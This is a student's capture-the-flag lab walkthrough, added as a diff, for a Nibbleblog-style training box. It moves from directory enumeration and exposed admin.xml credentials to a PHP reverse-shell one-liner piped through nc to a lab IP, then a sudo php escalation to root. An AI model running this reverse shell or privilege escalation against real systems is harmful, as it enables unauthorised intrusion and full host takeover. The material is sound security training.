@@ -1,0 +1,74 @@
+## Getting Started Knowledge Check 
+## In this lab, I used my knowledge gained durring the Nibblesblog Box Challenge to complete a similar task
+
+##I started by going to the target IP address and looking for obvious signs of misconfigurations or leads.
+##Result: I found a directoy in plain sight labeled "Theme" which lead me to the index directory of the webpage
+
+##I tried enumerating the directory path with web buster using the dir command.
+gobuster dir -u (targetURL/theme/) -w (wordlist file path)
+##Result: Gobuster returned three directories for that URL path, but all had the 403 status (insuf. permissions) meaning I could not access them.
+
+##Due to the failure of that directory enumeration leading nowwhere, I tried to just enumerating the target IP address as a URL without the found themes path. 
+gobuster dir -u (targetURL) -w (wordlist filepath) 
+## Result: Multiple directories were found with 301 and 200 HTTP status codes. Most notible is the admin directory 
+
+##I visited the /admin directory which brought me to a admin log in page, but I still needed the credentials. I turned my attention to the other directories I could poke around in. 
+##I visted the /backup directory which returned no results of credentials
+##I visted the /data directory which had a very juicy directory for users which contained the admin.xml file
+##Result: The admin.xml file contained the login credentials for admin
+##I attempted to login to the admin portal with the credentials and this proved to be unsuccessful.  
+##I looked harder at the admin password and noticed that the string of characters looked awfully like a hash value. 
+##I searched the hash value via search engine.
+##Result: I found that the hash value was translated into cleartext as "admin"
+
+##I went back to the admin page and logged in with the username and password as both "admin"
+##Result: SUCCESS! I was able to see the admin/pages.php page. 
+
+##Now I will attempt to poke around for potential areas of exploitation such as a .php file I can upload. 
+##Result: Under the Theme tab, there was an action to edit the theme which was a .php based file for the /index directory. 
+
+##I will created a reverse shell script to append to the theme.php file and reupload it. 
+<?php system ('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 10.10.14.53 9001 >/tmp/f'); ?>
+nc -lvnp 9001 
+##Saved the changes to the template.php and reloaded the url/index page to engage the reverse shell script 
+##Result: According to the netcat listener a successful connection has been established!!!!
+
+##Upon successful connection, I will attempt to locate the first flag by looking at the current directory for the user.txt file
+ls
+##Result: A list of files and directories were listed, but not the user.txt file.
+
+##I will attempt to move to the 'home' directory and check there
+cd /home
+ls
+##Result: I was able to move to the home directory and found the 'mrb3n' directory
+cd /mrb3n
+ls
+cat user.txt
+##Result: FIRST FLAG CAPTURED!!!!!!!!
+
+
+##I will now attempt to install a python terminal on the host machine to exploit it futher and begin privledge escalation. I will first start by checking to see if python is installed
+python3 --version
+##Result: Python3 was found running. 
+
+##I will now attempt to install the python terminal module 
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+##Result: The python terminal was created
+
+##I will now check and see which commands the user 'mrb3n' can run as sudo
+sudo -l
+##Result: mrb3n is able to run a /php file without the password for sudo in the /usr/bin
+
+##I will now attempt to gain a revserse shell using a command found from GTFObins for Sudo
+CMD="/bin/sh"
+sudo php -r "system('$CMD');"
+##Result: The command went through successfully and spawned a sudo shell environment
+
+##Confirm successful shell spawn
+whoami
+##Result: root
+##Change directory to root and attempt to locate the root.txt flag
+cd /root
+ls 
+cat root.txt
+##Result: FLAG CAPTURED!!!!
